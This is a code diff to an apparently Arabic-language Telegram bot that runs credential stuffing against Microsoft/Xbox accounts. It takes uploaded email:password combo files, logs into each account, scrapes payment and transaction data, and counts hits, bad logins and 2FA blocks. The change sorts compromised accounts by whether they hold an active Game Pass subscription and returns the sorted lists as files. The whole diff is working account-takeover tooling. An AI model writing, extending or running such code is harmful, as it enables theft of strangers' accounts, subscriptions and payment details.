@@ -48,6 +48,16 @@ BASE_COOKIES = {
     "MSFPC": "GUID=09547181a6984b52ad37278edb4b6ee6&HASH=0954&LV=202405&V=4&LU=1714868413949",
 }
 
+GAMEPASS_KEYWORDS = (
+    "game pass",
+    "gamepass",
+    "pc game pass",
+    "xbox game pass",
+    "game pass ultimate",
+    "xbox live gold",
+    "ea play",
+)
+
 
 def log_msg(tag: str, target: str, info: str) -> None:
     print(f"[{tag}] {target} -> {info}", flush=True)
@@ -88,6 +98,11 @@ def parse_combos_from_text(content: str):
             seen.add(pair)
             combos.append((username, password))
     return combos
+
+
+def has_gamepass_subscription(capture_data: str, pay_source: str, trans_source: str) -> bool:
+    combined = f"{capture_data or ''} {pay_source or ''} {trans_source or ''}".lower()
+    return any(kw in combined for kw in GAMEPASS_KEYWORDS)
 
 
 def parse_all_captures(pay_source: str, trans_source: str) -> str:
@@ -268,7 +283,8 @@ def check_single_account(username: str, password: str):
         trans_resp = session.get(trans_url, headers=pay_headers, timeout=TIMEOUT, verify=False)
 
         capture_data = parse_all_captures(pay_resp.text, trans_resp.text)
-        return ("HIT", capture_data)
+        is_gp = has_gamepass_subscription(capture_data, pay_resp.text, trans_resp.text)
+        return ("HIT", {"capture": capture_data, "gamepass": is_gp})
 
     except Exception as e:
         log_msg("CHECK_EXC", username, str(e))
@@ -309,7 +325,9 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
     total = len(combos)
     lock = threading.Lock()
     stats = {"hits": 0, "bad": 0, "two_fa": 0, "errors": 0, "checked": 0}
-    hit_lines = []
+    gamepass_lines = []
+    games_only_lines = []
+    seen_hits = set()
 
     done_event = threading.Event()
     status_holder = {"status_msg_id": None, "progress_msg_id": None}
@@ -365,22 +383,24 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
 
     def worker(combo):
         username, password = combo
-        status, capture_data = check_single_account(username, password)
+        status, info = check_single_account(username, password)
 
         if status == "HIT":
-            hit_line = f"{username}:{password} | {capture_data}"
-            try:
-                bot.send_message(
-                    chat_id,
-                    f"💎 <b>HIT</b>\n📧 <code>{username}</code>\n🔑 <code>{password}</code>\n📦 <code>{capture_data}</code>",
-                )
-            except Exception as e:
-                log_msg("TG_SEND", username, str(e))
+            info = info or {}
+            capture_data = info.get("capture", "Parsed with errors")
+            is_gp = bool(info.get("gamepass", False))
+            hit_key = f"{username}:{password}"
 
             with lock:
                 stats["checked"] += 1
+                if hit_key in seen_hits:
+                    return
+                seen_hits.add(hit_key)
                 stats["hits"] += 1
-                hit_lines.append(hit_line)
+                if is_gp:
+                    gamepass_lines.append(f"{username}:{password} | {capture_data} | كيم باص نشط")
+                else:
+                    games_only_lines.append(f"{username}:{password} | {capture_data} | العاب فقط")
         else:
             with lock:
                 stats["checked"] += 1
@@ -412,6 +432,8 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
         f"🏁 <b>انتهى الفحص</b>{no_hits_line}\n"
         f"━━━━━━━━━━━━━━━━━━━\n"
         f"💎 Hits: {stats['hits']}\n"
+        f"🎮 Game Pass: {len(gamepass_lines)}\n"
+        f"🕹️ العاب فقط: {len(games_only_lines)}\n"
         f"❌ Bad: {stats['bad']}\n"
         f"🔒 2FA: {stats['two_fa']}\n"
         f"⚠️ Errors: {stats['errors']}\n"
@@ -421,7 +443,18 @@ def run_scan_job(chat_id: int, combos, reply_to_msg_id=None):
     )
     bot.send_message(chat_id, summary)
 
-    send_temp_document(chat_id, f"hits_{chat_id}.txt", hit_lines, "📁 ملف النتائج (Hits)")
+    send_temp_document(
+        chat_id,
+        f"gamepass_hits_{chat_id}.txt",
+        gamepass_lines,
+        "📁 ملف حسابات كيم باص نشط",
+    )
+    send_temp_document(
+        chat_id,
+        f"games_only_hits_{chat_id}.txt",
+        games_only_lines,
+        "📁 ملف العاب فقط",
+    )
 
 
 @bot.message_handler(commands=["start"])
@@ -430,7 +463,7 @@ def cmd_start(message):
         return
     bot.reply_to(
         message,
-        "👋 أهلاً بك! أرسل ملف كومبو بصيغة <code>.txt</code> (بصيغة <code>email:password</code>) وسأبدأ فحصه وإرسال النتائج لك.",
+        "👋 أهلاً بك! أرسل ملف كومبو بصيغة <code>.txt</code> (بصيغة <code>email:password</code>) وسأبدأ فحصه وإرسال ملفات النتائج لك بعد الانتهاء.",
     )
 
 
